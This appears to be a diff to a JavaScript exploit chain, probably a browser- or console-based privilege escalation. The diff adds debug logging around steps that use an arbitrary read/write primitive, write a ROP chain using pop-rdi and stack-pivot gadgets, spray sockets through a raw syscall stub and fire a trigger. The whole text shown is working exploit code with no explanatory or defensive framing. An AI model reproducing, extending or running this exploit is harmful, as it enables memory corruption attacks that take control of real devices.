@@ -662,15 +662,21 @@ function run(){
                   _hk("[17] sfk done, writing F");
                   for(var ff0=0;ff0<6;ff0++) RW.write64(F+BigInt(ff0*8), NOOP_UC);
                   _hk("[18] F done, RBUF setup");
-                  RW.setWindow(RBUF); var rbO=Number(RBUF-RW.base); for(var rb0=0; rb0<2040; rb0+=8) RW.view.setBigUint64(rbO+rb0,0n,true);
+                  _hk("[18a] setWindow(RBUF) nb=0x"+(RBUF&~0xffffffffn).toString(16));
+                  RW.setWindow(RBUF);
+                  _hk("[18b] setWindow ok, zeroing rbO="+Number(RBUF-RW.base));
+                  var rbO=Number(RBUF-RW.base); for(var rb0=0; rb0<2040; rb0+=8) RW.view.setBigUint64(rbO+rb0,0n,true);
+                  _hk("[18c] RBUF zeroed, write8s");
                   RW.write8(RBUF+1n,254); RW.write8(RBUF+3n,127);
                   RW.write32(OLEN,2040);
+                  _hk("[18d] OLEN done, spray setup");
                   var sprayFds=[], sprayCalls=[];
                   var sockStub=mp+BigInt(SYSOFF[97]);
                   var SPRAY_N=80, SPRAY_BATCH=20;
                   var FDSTORE=baseAddr+0x3000n;
                   var fdStoreOff=Number(FDSTORE-0x200000000n);
                   RW.setWindow(0x200000000n);
+                  _hk("[18e] spray window set, starting batches");
                   var spHBV=new DataView(srcView.buffer);
                   var spHB8=new Uint8Array(srcView.buffer);
                   for(var spB=0; spB<SPRAY_N; spB+=SPRAY_BATCH){
@@ -688,6 +694,7 @@ function run(){
                     dv.setBigUint64(0x280, GD_POP_RDI, true);
                     dv.setBigUint64(0x288, baseAddr+0x7000n, true);
                     dv.setBigUint64(0x290, GD_MRSP_RDI, true);
+                    _hk("[18f] spray batch "+spB+"/"+SPRAY_N+" trig");
                     trig(22);
                     for(var spR=0; spR<spCnt; spR++){
                       var sfd=spHBV.getBigUint64(fdStoreOff+spR*8, true);
